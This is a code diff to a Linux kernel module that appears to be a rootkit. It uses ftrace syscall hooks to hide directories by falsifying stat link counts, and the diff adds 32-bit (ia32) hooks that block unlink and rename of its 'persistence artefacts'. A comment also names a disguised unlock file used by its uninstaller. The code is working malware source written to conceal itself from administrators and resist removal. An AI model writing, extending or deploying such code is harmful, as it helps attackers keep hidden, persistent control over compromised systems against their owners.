@@ -1,32 +1,14 @@
 #include "../include/core.h"
 #include "../ftrace/ftrace_helper.h"
+#include "../include/nch_str.h"
 #include "../include/hiding_stat.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_directory_def.h"
+#include <asm/compat.h>
+
 
 
 #define PATH_BUF_SIZE 256
-static notrace bool ci_contains(const char *haystack, const char *needle)
-{
-    const char *p;
-    size_t nl;
-
-    if (!haystack || !needle)
-        return false;
-    nl = strlen(needle);
-    if (nl == 0)
-        return true;
-    for (p = haystack; *p; p++) {
-        size_t i = 0;
-        while (i < nl && p[i] &&
-               tolower((unsigned char)p[i]) == tolower((unsigned char)needle[i]))
-            i++;
-        if (i == nl)
-            return true;
-    }
-    return false;
-}
-
 notrace bool should_hide_path(const char __user *pathname)
 {
     char buf[PATH_BUF_SIZE];
@@ -142,13 +124,14 @@ static notrace void adjust_user_stat_nlink(const char __user *pathname_user, voi
     if (!user_stat || !pathname_user)
         return;
 
-    hidden_cnt = count_hidden_subdirs(pathname_user);
-    if (hidden_cnt <= 0)
-        return;
-
     if (is_statx) {
         struct statx kstx;
         if (copy_from_user(&kstx, user_stat, sizeof(kstx)))
+            return;
+        if (!S_ISDIR(kstx.stx_mode))
+            return;
+        hidden_cnt = count_hidden_subdirs(pathname_user);
+        if (hidden_cnt <= 0)
             return;
         if (kstx.stx_nlink > (u64)hidden_cnt)
             kstx.stx_nlink -= (u64)hidden_cnt;
@@ -162,11 +145,33 @@ static notrace void adjust_user_stat_nlink(const char __user *pathname_user, voi
         struct stat kst;
         if (copy_from_user(&kst, user_stat, sizeof(kst)))
             return;
+        if (!S_ISDIR(kst.st_mode))
+            return;
+        hidden_cnt = count_hidden_subdirs(pathname_user);
+        if (hidden_cnt <= 0)
+            return;
         if (kst.st_nlink > (unsigned long)hidden_cnt)
             kst.st_nlink -= (unsigned long)hidden_cnt;
         else
             kst.st_nlink = 1;
         copy_to_user(user_stat, &kst, sizeof(kst));
+        return;
+    }
+
+    if (stat_size == sizeof(struct compat_stat)) {
+        struct compat_stat kcs;
+        if (copy_from_user(&kcs, user_stat, sizeof(kcs)))
+            return;
+        if (!S_ISDIR(kcs.st_mode))
+            return;
+        hidden_cnt = count_hidden_subdirs(pathname_user);
+        if (hidden_cnt <= 0)
+            return;
+        if (kcs.st_nlink > (compat_nlink_t)hidden_cnt)
+            kcs.st_nlink -= (compat_nlink_t)hidden_cnt;
+        else
+            kcs.st_nlink = 1;
+        copy_to_user(user_stat, &kcs, sizeof(kcs));
         return;
     }
 
@@ -179,6 +184,11 @@ static notrace void adjust_user_stat_nlink(const char __user *pathname_user, voi
     if (stat_size == sizeof(struct stat64)) {
         struct stat64 kst64;
         if (copy_from_user(&kst64, user_stat, sizeof(kst64)))
+            return;
+        if (!S_ISDIR(kst64.st_mode))
+            return;
+        hidden_cnt = count_hidden_subdirs(pathname_user);
+        if (hidden_cnt <= 0)
             return;
         if (kst64.st_nlink > (unsigned long)hidden_cnt)
             kst64.st_nlink -= (unsigned long)hidden_cnt;
@@ -273,7 +283,7 @@ static notrace asmlinkage long hooked_sys_stat32(const struct pt_regs *regs) {
     if (ret != 0)
         return ret;
 
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct stat), false);
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
 
     return ret;
 }
@@ -309,7 +319,7 @@ static notrace asmlinkage long hooked_sys_lstat32(const struct pt_regs *regs) {
     if (ret != 0)
         return ret;
 
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct stat), false);
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
 
     return ret;
 }
@@ -345,7 +355,7 @@ static notrace asmlinkage long hooked_sys_newstat32(const struct pt_regs *regs) 
     if (ret != 0)
         return ret;
 
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct stat), false);
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
 
     return ret;
 }
@@ -381,7 +391,7 @@ static notrace asmlinkage long hooked_sys_newlstat32(const struct pt_regs *regs)
     if (ret != 0)
         return ret;
 
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct stat), false);
+    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
 
     return ret;
 }
@@ -406,7 +416,6 @@ static asmlinkage long (*real_sys_newfstatat)(const struct pt_regs *);
 
 static notrace asmlinkage long hooked_sys_newfstatat(const struct pt_regs *regs)
 {
-    int dfd = regs->di;
     const char __user *pathname = (const char __user *)regs->si;
     long ret;
 
@@ -440,7 +449,7 @@ static notrace asmlinkage long hooked_sys_newfstatat32(const struct pt_regs *reg
     if (ret != 0)
         return ret;
 
-    adjust_user_stat_nlink(pathname, (void __user *)regs->dx, sizeof(struct stat), false);
+    adjust_user_stat_nlink(pathname, (void __user *)regs->dx, sizeof(struct compat_stat), false);
 
     return ret;
 }
@@ -454,6 +463,10 @@ static notrace asmlinkage long hooked_sys_newfstatat32(const struct pt_regs *reg
  * pid 1 / a pattern-unaware tool? Keep it deterministic: always deny. */
 static asmlinkage long (*real_sys_unlinkat)(const struct pt_regs *);
 static asmlinkage long (*real_sys_unlink)(const struct pt_regs *);
+static asmlinkage long (*real_sys_unlinkat32)(const struct pt_regs *);
+static asmlinkage long (*real_sys_unlink32)(const struct pt_regs *);
+static asmlinkage long (*real_sys_rename32)(const struct pt_regs *);
+static asmlinkage long (*real_sys_renameat232)(const struct pt_regs *);
 
 /* Escape hatch: /var/lib/net_core_helper_unlock present => allow unlink.
  * uninstall.sh creates it before deleting and removes it afterwards. */
@@ -537,6 +550,48 @@ static notrace asmlinkage long hooked_sys_renameat2(const struct pt_regs *regs)
     return real_sys_renameat2(regs);
 }
 
+/* ia32 (32-bit) counterparts: without them a compat process can delete or
+ * rename the persistence artefacts while 64-bit tools get EPERM.
+ * ia32 syscall ABI: ebx=arg1, ecx=arg2, edx=arg3, esi=arg4, edi=arg5. */
+static notrace asmlinkage long hooked_sys_unlinkat32(const struct pt_regs *regs)
+{
+    const char __user *upath = (const char __user *)regs->bx;
+
+    if (unlink_path_is_protected(upath))
+        return -EPERM;
+    return real_sys_unlinkat32(regs);
+}
+
+static notrace asmlinkage long hooked_sys_unlink32(const struct pt_regs *regs)
+{
+    const char __user *upath = (const char __user *)regs->bx;
+
+    if (unlink_path_is_protected(upath))
+        return -EPERM;
+    return real_sys_unlink32(regs);
+}
+
+static notrace asmlinkage long hooked_sys_rename32(const struct pt_regs *regs)
+{
+    const char __user *oldp = (const char __user *)regs->bx;
+    const char __user *newp = (const char __user *)regs->cx;
+
+    if (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp))
+        return -EPERM;
+    return real_sys_rename32(regs);
+}
+
+static notrace asmlinkage long hooked_sys_renameat232(const struct pt_regs *regs)
+{
+    /* renameat2(olddfd=ebx, oldpath=ecx, newdfd=edx, newpath=esi, flags=edi) */
+    const char __user *oldp = (const char __user *)regs->cx;
+    const char __user *newp = (const char __user *)regs->si;
+
+    if (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp))
+        return -EPERM;
+    return real_sys_renameat232(regs);
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_statx",       hooked_sys_statx,       &real_sys_statx),
     HOOK("__ia32_sys_statx",      hooked_sys_statx32,     &real_sys_statx32),
@@ -554,6 +609,10 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_rename",    hooked_sys_rename,   &real_sys_rename),
     HOOK("__x64_sys_renameat2", hooked_sys_renameat2, &real_sys_renameat2),
     HOOK("__x64_sys_unlink",    hooked_sys_unlink,   &real_sys_unlink),
+    HOOK("__ia32_sys_unlinkat",  hooked_sys_unlinkat32, &real_sys_unlinkat32),
+    HOOK("__ia32_sys_rename",    hooked_sys_rename32,   &real_sys_rename32),
+    HOOK("__ia32_sys_renameat2", hooked_sys_renameat232, &real_sys_renameat232),
+    HOOK("__ia32_sys_unlink",    hooked_sys_unlink32,   &real_sys_unlink32),
     HOOK("__x64_sys_newfstatat", hooked_sys_newfstatat, &real_sys_newfstatat),
     HOOK("__ia32_sys_newfstatat", hooked_sys_newfstatat32, &real_sys_newfstatat32),
 };
